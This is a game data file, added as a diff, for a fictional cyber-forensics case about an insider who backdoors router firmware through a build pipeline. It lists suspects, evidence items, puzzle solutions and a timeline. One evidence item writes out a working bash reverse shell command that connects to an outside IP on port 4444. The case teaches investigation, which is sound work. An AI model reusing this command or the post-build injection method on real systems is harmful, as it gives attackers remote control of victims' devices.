@@ -1,0 +1,506 @@
+{
+  "id": "case_poisonedpatch",
+  "title": "Poisoned Patch",
+  "shortDescription": "Malicious Firmware Update Attack",
+  "difficulty": "hard",
+  "theme": "Firmware Attack & Industrial Sabotage",
+  "estimatedDuration": "50\u201365 min",
+  "caseNumber": "3005",
+  "status": "Locked",
+  "tutorialEnabled": false,
+  "briefing": {
+    "incidentSummary": "Industrial routers at 6 manufacturing plants across India began malfunctioning simultaneously.\n\nAll 6 had applied a firmware update pushed from the vendor's official update server 48 hours earlier.\n\nThe update was legitimate \u2014 except for 14 lines of code added at the end that opened a persistent reverse shell on port 4444.\n\nSomeone had access to the vendor's build pipeline.",
+    "missionText": "Your Mission:\n\n\u203a Identify who injected code into the firmware build\n\n\u203a Trace the reverse shell to its operator\n\n\u203a Establish whether this was espionage or sabotage\n\n\u203a Collect at least 4 correct evidences\n\n\u203a Flag the right suspect"
+  },
+  "suspects": [
+    {
+      "id": "cyrus_f",
+      "name": "Cyrus F",
+      "role": "Firmware Build Engineer",
+      "department": "NetEdge Vendor \u2014 Firmware Team",
+      "riskLevel": "high",
+      "isGuilty": true,
+      "digitalFootprint": {
+        "ipActivity": "172.16.8.55 \u2014 CI pipeline access logged",
+        "deviceUsage": "CYRUS-WS \u2014 build machine",
+        "locationTrace": "NetEdge Office \u2014 Hyderabad",
+        "vpnCheck": "Internal network \u2014 no VPN"
+      },
+      "profileNotes": "Had write access to the firmware CI/CD pipeline. Injected 14 lines of shell code into the post-build script 72 hours before the update was released. Was approached by a competitor 4 months ago at a trade conference \u2014 financial deposits of \u20b96 lakh followed. Built the backdoor to give the competitor persistent access to client networks.",
+      "image": "assets/avatars/cyrus_f.png",
+      "description": "Cyrus F is a person of interest in this case. Their motives and involvement remain under investigation."
+    },
+    {
+      "id": "vendor_qa",
+      "name": "Shilpa R",
+      "role": "QA Engineer",
+      "department": "NetEdge Vendor \u2014 Quality Assurance",
+      "riskLevel": "medium",
+      "isGuilty": false,
+      "digitalFootprint": {
+        "ipActivity": "172.16.8.33 \u2014 QA test environment",
+        "deviceUsage": "QA-WS-02 \u2014 test bench",
+        "locationTrace": "NetEdge Office \u2014 QA Floor",
+        "vpnCheck": "No VPN detected"
+      },
+      "profileNotes": "Approved the firmware build after standard QA \u2014 did not scan for post-build script changes. Not complicit; the injection happened after her sign-off checkpoint.",
+      "image": "assets/avatars/vendor_qa.png",
+      "description": "Shilpa R is a person of interest in this case. Their motives and involvement remain under investigation."
+    },
+    {
+      "id": "plant_it",
+      "name": "Govind M",
+      "role": "IT Manager \u2014 Manufacturing Plant",
+      "department": "Client Plant \u2014 Nagpur",
+      "riskLevel": "medium",
+      "isGuilty": false,
+      "digitalFootprint": {
+        "ipActivity": "192.168.100.5 \u2014 plant internal",
+        "deviceUsage": "GOVIND-WS \u2014 plant IT office",
+        "locationTrace": "Manufacturing Plant, Nagpur",
+        "vpnCheck": "No VPN detected"
+      },
+      "profileNotes": "Applied the firmware update as part of scheduled maintenance. Had no reason to suspect it was tampered. Raised the first alarm when routers started dropping connections.",
+      "image": "assets/avatars/plant_it.png",
+      "description": "Govind M is a person of interest in this case. Their motives and involvement remain under investigation."
+    },
+    {
+      "id": "ci_admin",
+      "name": "Farida K",
+      "role": "DevOps / CI Admin",
+      "department": "NetEdge Vendor \u2014 Infrastructure",
+      "riskLevel": "medium",
+      "isGuilty": false,
+      "digitalFootprint": {
+        "ipActivity": "172.16.8.10 \u2014 CI server admin",
+        "deviceUsage": "FARIDA-WS \u2014 CI admin machine",
+        "locationTrace": "NetEdge Office \u2014 DevOps Floor",
+        "vpnCheck": "No VPN detected"
+      },
+      "profileNotes": "Manages the CI pipeline infrastructure but has no write access to build scripts \u2014 that permission is limited to firmware engineers. Her access logs show no activity during the injection window.",
+      "image": "assets/avatars/ci_admin.png",
+      "description": "Farida K is a person of interest in this case. Their motives and involvement remain under investigation."
+    }
+  ],
+  "evidencePanels": [
+    {
+      "id": "chat",
+      "label": "Chat Logs",
+      "icon": "chat_bubble_outline",
+      "evidenceType": "chat",
+      "unlockedBy": null,
+      "items": [
+        {
+          "id": "chat_conference",
+          "label": "Great meeting you at NetConnect. The offer stands \u2014 reach out when ready.",
+          "sender": "Unknown Contact (competitor)",
+          "isKeyEvidence": true,
+          "isSuspect": true,
+          "detail": "LinkedIn message to Cyrus F from an account traced to a competitor's business development team \u2014 4 months before the attack. The 'offer' preceded the financial deposits by 2 weeks.",
+          "pointsToSuspect": "cyrus_f"
+        },
+        {
+          "id": "chat_shell_command",
+          "label": "bash -i >& /dev/tcp/185.220.88.44/4444 0>&1",
+          "sender": "Injected Firmware Code",
+          "isKeyEvidence": true,
+          "isSuspect": true,
+          "detail": "The 14-line injection extracted from the firmware binary. This specific bash reverse shell command opens a persistent connection to IP 185.220.88.44 on port 4444 \u2014 allowing the operator to send commands to any router running this firmware.",
+          "pointsToSuspect": "cyrus_f"
+        },
+        {
+          "id": "chat_plant_alarm",
+          "label": "Router R-04 keeps dropping packets. Rebooted 3x. No fix. Something is wrong.",
+          "sender": "Govind M (plant IT Slack)",
+          "isKeyEvidence": false,
+          "isSuspect": false,
+          "detail": "First alarm raised by the plant IT manager. The reverse shell was consuming bandwidth and interfering with normal routing \u2014 causing the packet drops that exposed the attack.",
+          "pointsToSuspect": null
+        }
+      ],
+      "minigame": null
+    },
+    {
+      "id": "files",
+      "label": "Files",
+      "icon": "folder_outlined",
+      "evidenceType": "files",
+      "unlockedBy": null,
+      "items": [
+        {
+          "id": "file_git_diff",
+          "label": "firmware_build_script_diff.txt",
+          "detail": "Git diff of the firmware post-build script (build/scripts/post_build.sh) showing commit 7f3a9d2, authored by CYRUS-WS using Cyrus F's GPG signing key, timestamped 72 hours before the firmware release. The diff shows 14 lines added at the end of the network initialisation block \u2014 after all legitimate configuration steps complete. The added block: sets a variable SHELL_HOST to 185.220.88.44, opens a /dev/tcp connection to port 4444, redirects stdin/stdout/stderr to the socket, and launches bash in interactive mode. This is a textbook bash reverse shell one-liner, split across 14 lines with obfuscating variable names to avoid simple string matching. The script passes standard bash syntax validation \u2014 no linting tool flags it. The commit message reads 'fix: cleanup unused env vars after network init' \u2014 a plausible and inconspicuous description that would not raise concern during a code review.",
+          "isKeyEvidence": true,
+          "pointsToSuspect": "cyrus_f",
+          "metadata": {
+            "size": "0.3 MB",
+            "modifier": "Git Repository",
+            "modifiedAt": "72 hrs before release"
+          }
+        },
+        {
+          "id": "file_financial",
+          "label": "financial_deposit_trace.pdf",
+          "detail": "Financial forensics report on Cyrus F's secondary bank account (ICICI account ending 7741). Three deposits were received: \u20b92 lakh on Week 1, \u20b92 lakh on Week 5, and \u20b92 lakh on Week 9 \u2014 totalling \u20b96 lakh. Each transfer originated from 'InnoEdge Tech Solutions LLP', a company registered in Pune 1 week before the first LinkedIn contact with Cyrus F. InnoEdge's registered director is a retired civil servant with no technology background \u2014 a nominee director arrangement commonly used to obscure beneficial ownership. InnoEdge's bank account received its only funding from a foreign inward remittance from a Singapore-registered entity 2 days before each transfer to Cyrus F \u2014 suggesting a 3-layer payment chain: foreign principal \u2192 InnoEdge (domestic shell) \u2192 Cyrus F. The payment timing correlates with milestones: first payment after LinkedIn contact, second after the backdoor code was written, third after the firmware was shipped to clients.",
+          "isKeyEvidence": true,
+          "pointsToSuspect": "cyrus_f",
+          "metadata": {
+            "size": "0.9 MB",
+            "modifier": "Financial Forensics",
+            "modifiedAt": "Post-incident"
+          }
+        },
+        {
+          "id": "file_firmware_diff",
+          "label": "firmware_binary_analysis.pdf",
+          "detail": "Binary analysis comparing firmware version 4.1.8 (previous clean release) and version 4.1.9 (shipped with backdoor). Analysis tool: Ghidra with a custom NetEdge MIPS architecture plugin. Findings: 4,847 bytes of additional code present in v4.1.9 that are absent in v4.1.8. All 4,847 bytes are located in the network initialisation function at address 0x80041A20. The legitimate network init code (interfaces, routing, DNS) is unchanged \u2014 the addition is appended after the final legitimate instruction. The additional code compiles to the bash reverse shell sequence \u2014 the post-build script injection was compiled into the binary at build time, exactly as designed. Every other function in the binary is byte-for-byte identical between versions. The checksum in the firmware's header was updated to reflect the new binary \u2014 this requires write access to the build pipeline, confirming an insider rather than an external binary patch.",
+          "isKeyEvidence": true,
+          "pointsToSuspect": "cyrus_f",
+          "metadata": {
+            "size": "3.2 MB",
+            "modifier": "Firmware Analysis Lab",
+            "modifiedAt": "Post-incident"
+          }
+        }
+      ],
+      "hiddenItem": {
+        "id": "file_c2_server",
+        "label": "reverse_shell_c2_trace.txt",
+        "detail": "VPS and company ownership records for the C2 server at IP 185.220.88.44. The VPS is hosted at a Frankfurt data centre, provisioned under the company name 'InnoEdge Tech Solutions LLP' \u2014 the same entity that made the three payments to Cyrus F. The server was provisioned 3 weeks before the backdoored firmware was released, confirming advance preparation. Root SSH access to the server was established from IP 172.16.8.55 \u2014 Cyrus F's internal workstation IP at NetEdge \u2014 during a 14-minute session at 11:42 PM, 4 days before the firmware release. This session installed the netcat listener on port 4444. Server logs from the C2 show it received 6 simultaneous inbound connections within 10 minutes of the firmware update being applied at the first client plant \u2014 each connection originating from a different plant's router IP. The C2 operator connected to session 1 at 02:31 AM and issued 14 shell commands before all sessions were terminated by the plant's network team.",
+        "isKeyEvidence": true,
+        "pointsToSuspect": "cyrus_f",
+        "unlockedByMinigame": "c2_decode",
+        "metadata": {
+          "size": "0.4 MB",
+          "modifier": "Network Forensics",
+          "modifiedAt": "Post-incident"
+        }
+      },
+      "minigame": {
+        "id": "c2_decode",
+        "type": "code_crack",
+        "title": "Access C2 Server Admin Panel",
+        "hint": "Crack the C2 server's 3-character authentication token.",
+        "solution": "7E1",
+        "maxHints": 3,
+        "hints": [
+          "The first character is an odd single digit.",
+          "The second is a hex letter near the middle of the alphabet.",
+          "The code is 7E1"
+        ],
+        "onSuccess": {
+          "unlocksHiddenItem": "file_c2_server",
+          "message": "BREAKTHROUGH \u2014 reverse_shell_c2_trace.txt confirmed. The C2 server is owned by the same shell company that paid Cyrus F. The backdoor and the payment are from the same source."
+        }
+      }
+    },
+    {
+      "id": "meta",
+      "label": "Metadata",
+      "icon": "data_object",
+      "evidenceType": "meta",
+      "unlockedBy": null,
+      "items": [
+        {
+          "id": "meta_build_access",
+          "label": "CI Pipeline Write Access Log",
+          "detail": "Only 3 engineers had write access to the firmware post-build script at the time of injection. Access audit shows only Cyrus F accessed the script during the injection window \u2014 the other two were on leave.",
+          "isKeyEvidence": true,
+          "pointsToSuspect": "cyrus_f",
+          "rows": [
+            {
+              "key": "Engineers With Write Access",
+              "value": "3 total"
+            },
+            {
+              "key": "Access During Window",
+              "value": "Only Cyrus F",
+              "highlight": true
+            },
+            {
+              "key": "Others",
+              "value": "On leave \u2014 confirmed by HR",
+              "highlight": true
+            }
+          ]
+        },
+        {
+          "id": "meta_shell_timing",
+          "label": "Reverse Shell First Activation",
+          "detail": "Port 4444 connection first established 6 minutes after the first plant applied the update \u2014 confirming the shell activates automatically on boot. All 6 plants' routers were beaconing to the same C2 IP simultaneously within 48 hours.",
+          "isKeyEvidence": true,
+          "pointsToSuspect": "cyrus_f",
+          "rows": [
+            {
+              "key": "First Beacon",
+              "value": "6 minutes post-update install"
+            },
+            {
+              "key": "C2 IP",
+              "value": "185.220.88.44",
+              "highlight": true
+            },
+            {
+              "key": "Affected Plants",
+              "value": "6 \u2014 all beaconing simultaneously",
+              "highlight": true
+            }
+          ]
+        },
+        {
+          "id": "meta_qa_flag",
+          "label": "QA Engineer Sign-off Timing",
+          "detail": "Shilpa R (QA Engineer) approved build 4.1.9 at 14:22 \u2014 48 hours after Cyrus F's malicious commit and 24 hours before release. The approval came after her standard test suite passed. A security researcher suggested Shilpa may have been complicit since she approved the build. However, post-build script changes are not within the standard QA test scope \u2014 they run after the binary is compiled and tested. The injection point was specifically chosen to be post-QA.",
+          "isKeyEvidence": false,
+          "pointsToSuspect": "vendor_qa",
+          "rows": [
+            {
+              "key": "QA Approval",
+              "value": "Shilpa R \u2014 14:22, 48hrs post-commit"
+            },
+            {
+              "key": "Test Scope",
+              "value": "Binary functionality \u2014 not post-build scripts",
+              "highlight": true
+            },
+            {
+              "key": "Injection Point",
+              "value": "Post-build script \u2014 outside QA scope",
+              "highlight": true
+            },
+            {
+              "key": "Conclusion",
+              "value": "Negligent oversight \u2014 not complicit"
+            }
+          ],
+          "irrelevantReason": "Post-build script changes fall outside standard QA scope. The injection was deliberately placed there to avoid detection. Shilpa is not complicit."
+        }
+      ],
+      "minigame": {
+        "id": "meta_correlate_patch",
+        "type": "metadata_correlation",
+        "title": "Correlate Build Pipeline Metadata",
+        "hint": "Match each build metadata fragment to the engineer it identifies.",
+        "instruction": "Three metadata fragments from the CI build pipeline. Match each to the correct team member.",
+        "fragments": [
+          {
+            "id": "frag_a",
+            "label": "Git Commit Author IP",
+            "value": "172.16.8.55 \u2014 dedicated to CYRUS-WS",
+            "correctSuspectId": "cyrus_f",
+            "explanation": "Static internal IP permanently assigned to Cyrus F's build workstation \u2014 no shared access."
+          },
+          {
+            "id": "frag_b",
+            "label": "QA Approval Timestamp",
+            "value": "14:22 \u2014 48hrs after malicious commit",
+            "correctSuspectId": "vendor_qa",
+            "explanation": "Shilpa R approved the build 48 hours after the injection \u2014 post-build scripts are outside QA scope."
+          },
+          {
+            "id": "frag_c",
+            "label": "CI Pipeline Write Access",
+            "value": "Only 3 engineers \u2014 2 on leave during window",
+            "correctSuspectId": "cyrus_f",
+            "explanation": "Of 3 engineers with write access, only Cyrus F was present during the injection window."
+          }
+        ],
+        "suspects": [
+          {
+            "id": "cyrus_f",
+            "label": "Cyrus F \u2014 Firmware Engineer"
+          },
+          {
+            "id": "vendor_qa",
+            "label": "Shilpa R \u2014 QA Engineer"
+          },
+          {
+            "id": "ci_admin",
+            "label": "Farida K \u2014 CI Admin"
+          }
+        ],
+        "maxHints": 3,
+        "hints": [
+          "Static internal IPs are assigned permanently to specific workstations.",
+          "QA engineers sign off on binary functionality \u2014 not post-build scripts.",
+          "If 2 of 3 engineers are on leave, the field of suspects narrows significantly."
+        ],
+        "onSuccess": {
+          "unlocksHiddenItem": "file_c2_server",
+          "message": "BREAKTHROUGH \u2014 Build pipeline metadata correlated. Cyrus F is the only engineer with both access and presence during the injection window."
+        }
+      }
+    },
+    {
+      "id": "ip",
+      "label": "IP Traces",
+      "icon": "wifi",
+      "evidenceType": "ip",
+      "unlockedBy": null,
+      "items": [
+        {
+          "id": "ip_c2",
+          "label": "Reverse Shell C2 Server",
+          "detail": "IP 185.220.88.44 received beacons from all 6 plant routers. VPS registered to InnoEdge Tech \u2014 the shell company linked to Cyrus F's payments. Active listening on port 4444 confirmed by packet capture.",
+          "isKeyEvidence": true,
+          "pointsToSuspect": "cyrus_f",
+          "rows": [
+            {
+              "key": "C2 IP",
+              "value": "185.220.88.44",
+              "highlight": true
+            },
+            {
+              "key": "Registered To",
+              "value": "InnoEdge Tech (Cyrus F's payer)",
+              "highlight": true
+            },
+            {
+              "key": "Port",
+              "value": "4444 \u2014 reverse shell listener",
+              "highlight": true
+            }
+          ]
+        },
+        {
+          "id": "ip_build_machine",
+          "label": "Build Injection Source",
+          "detail": "IP 172.16.8.55 made the git commit that injected the backdoor. This is the internal IP permanently assigned to CYRUS-WS \u2014 Cyrus F's build workstation. No shared machine use.",
+          "isKeyEvidence": true,
+          "pointsToSuspect": "cyrus_f",
+          "rows": [
+            {
+              "key": "Commit Source IP",
+              "value": "172.16.8.55",
+              "highlight": true
+            },
+            {
+              "key": "Assigned To",
+              "value": "CYRUS-WS \u2014 Cyrus F exclusive",
+              "highlight": true
+            },
+            {
+              "key": "Shared Machine?",
+              "value": "No \u2014 dedicated workstation"
+            }
+          ]
+        }
+      ],
+      "minigame": {
+        "id": "ip_trace_patch",
+        "type": "ip_trace",
+        "title": "Trace the C2 Server Connection",
+        "hint": "The reverse shell beacons came from 6 factories. Trace them back to the C2 server IP.",
+        "solution": "185.220.88.44",
+        "decoys": [
+          "172.16.8.55",
+          "185.220.88.44",
+          "192.168.100.5",
+          "10.0.0.254",
+          "45.33.99.12"
+        ],
+        "maxHints": 3,
+        "hints": [
+          "The C2 server is hosted on a Frankfurt VPS. Look for a 185.x.x.x range.",
+          "Second octet is 220 \u2014 consistent with a German data centre block.",
+          "The C2 server IP is 185.220.88.44"
+        ],
+        "onSuccess": {
+          "unlocksHiddenItem": "file_c2_server",
+          "message": "BREAKTHROUGH \u2014 C2 server at 185.220.88.44 confirmed. Ownership traces back to Cyrus F's shell company."
+        }
+      }
+    }
+  ],
+  "timeline": [
+    {
+      "time": "4 Months Prior",
+      "title": "LinkedIn Contact",
+      "description": "Competitor approaches Cyrus F at trade conference",
+      "severity": "high"
+    },
+    {
+      "time": "2 Months Prior",
+      "title": "Payments Begin",
+      "description": "\u20b96 lakh deposited in 3 tranches from InnoEdge Tech",
+      "severity": "critical"
+    },
+    {
+      "time": "72 Hours Before Release",
+      "title": "Backdoor Injected",
+      "description": "14-line reverse shell added to firmware post-build script",
+      "severity": "critical"
+    },
+    {
+      "time": "48 Hours Before Release",
+      "title": "QA Approved",
+      "description": "Shilpa R approves build \u2014 injection not detected",
+      "severity": "high"
+    },
+    {
+      "time": "Release Day",
+      "title": "Firmware Pushed to 6 Plants",
+      "description": "All 6 manufacturing plants apply the update",
+      "severity": "critical"
+    },
+    {
+      "time": "6 Minutes Post-Update",
+      "title": "Reverse Shell Activates",
+      "description": "All 6 routers begin beaconing to 185.220.88.44",
+      "severity": "critical"
+    },
+    {
+      "time": "48 Hours Later",
+      "title": "Plant Raises Alarm",
+      "description": "Govind M reports packet drops \u2014 investigation begins",
+      "severity": "high"
+    }
+  ],
+  "winCondition": {
+    "guiltySuspectId": "cyrus_f",
+    "minCorrectEvidence": 4
+  },
+  "correctEvidenceIds": [
+    "chat_conference",
+    "chat_shell_command",
+    "file_git_diff",
+    "file_financial",
+    "file_firmware_diff",
+    "meta_build_access",
+    "meta_shell_timing",
+    "ip_c2",
+    "ip_build_machine",
+    "file_c2_server"
+  ],
+  "outcomes": {
+    "perfect": {
+      "condition": "correct_suspect_and_evidence_gte_4",
+      "title": "Case Solved!",
+      "subtitle": "Cyrus F exposed as the firmware backdoor author.",
+      "label": "CASE CLOSED",
+      "xp": 15
+    },
+    "partial": {
+      "condition": "correct_suspect_and_evidence_lt_4",
+      "title": "Insufficient Evidence",
+      "subtitle": "Correct suspect but the chain is incomplete.",
+      "label": "PARTIAL",
+      "xp": 5
+    },
+    "wrongAccusation": {
+      "condition": "wrong_suspect",
+      "title": "Wrong Suspect",
+      "subtitle": "The real culprit was Cyrus F.",
+      "label": "CASE FAILED",
+      "xp": 0
+    },
+    "coldCase": {
+      "condition": "correct_suspect_and_evidence_eq_0",
+      "title": "Case Gone Cold",
+      "subtitle": "No evidence collected.",
+      "label": "COLD CASE",
+      "xp": 0
+    }
+  }
+}
